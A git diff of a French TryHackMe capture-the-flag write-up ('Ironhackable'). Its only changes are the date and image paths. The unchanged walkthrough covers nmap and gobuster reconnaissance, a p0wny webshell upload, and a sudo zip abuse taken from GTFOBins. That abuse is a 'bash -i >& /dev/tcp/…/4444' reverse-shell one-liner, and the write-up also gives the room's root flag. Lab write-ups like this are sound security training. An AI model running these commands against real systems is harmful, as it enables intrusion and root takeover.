@@ -1,6 +1,6 @@
 ---
 title: "Ironhackable — De la reconnaissance web au root via un webshell et GTFOBins"
-date: AAAA-MM-JJ
+date: 2026-06-27
 platform: TryHackMe
 category: penetration-testing
 difficulty: Medium
@@ -24,7 +24,7 @@ Scan complet des ports :
 
     nmap -sS -Pn -T5 -p- 10.82.179.34
 
-![nmap scan report showing 3 ports identified and 2 open](image-3.png)
+![nmap scan report showing 3 ports identified and 2 open](../../assets/Ironhackable/image-3.png)
 
 3 ports exposés, 2 ouverts, 1 fermé (1337).
 
@@ -32,7 +32,7 @@ Identification du service web sur le port 80 :
 
     nmap -sV -p80 10.82.179.34
 
-![nmap report with web server service identified](image-5.png)
+![nmap report with web server service identified](../../assets/Ironhackable/image-5.png)
 
 Serveur web : Apache/2.4.41.
 
@@ -40,7 +40,7 @@ Brute-force des répertoires cachés avec gobuster :
 
     gobuster dir -u 10.82.179.34 -w /usr/share/wordlists/seclists/Discovery/Web-Content/raft-large-directories.txt
 
-![dirbuster report with 4 directories found](image-4.png)
+![dirbuster report with 4 directories found](../../assets/Ironhackable/image-4.png)
 
 4 répertoires découverts, dont un particulièrement intéressant : `uploads`.
 
@@ -63,7 +63,7 @@ Upload du webshell (p0wny@shell) via ce formulaire :
 
 Accès au shell une fois le fichier déposé :
 
-![screenshot of the p0wnyshell reverse shell](image-6.png)
+![screenshot of the p0wnyshell reverse shell](../../assets/Ironhackable/image-6.png)
 
 En parcourant le système, découverte d'un dossier utilisateur `Ironhackable` contenant le user flag.
 
@@ -75,21 +75,21 @@ Vérification des droits sudo de l'utilisateur courant :
 
     sudo -l
 
-![result of sudo -l command showing the zip package](image-7.png)
+![result of sudo -l command showing the zip package](../../assets/Ironhackable/image-7.png)
 
 Le binaire `zip` est utilisable en sudo sans mot de passe — recherche sur GTFOBins pour la technique d'abus :
 
-![screenshot of GTFOBins website regarding the zip bin](image-8.png)
+![screenshot of GTFOBins website regarding the zip bin](../../assets/Ironhackable/image-8.png)
 
 Mise en écoute côté attaquant (`nc -nlvp 4444`), puis abus du binaire zip pour obtenir un shell root :
 
     sudo zip /tmp/f /etc/hosts -T -TT 'bash -c "bash -i >& /dev/tcp/192.168.133.148/4444 0>&1" #'
 
-![root shell accessed in the terminal](image-9.png)
+![root shell accessed in the terminal](../../assets/Ironhackable/image-9.png)
 
 Dans le dossier root, le flag est stocké sous forme de hash — cassé via CrackStation :
 
-![crackstation screenshot of the hash decrypted](image-10.png)
+![crackstation screenshot of the hash decrypted](../../assets/Ironhackable/image-10.png)
 
 **Root flag : `THM{ironhawk}`**
 
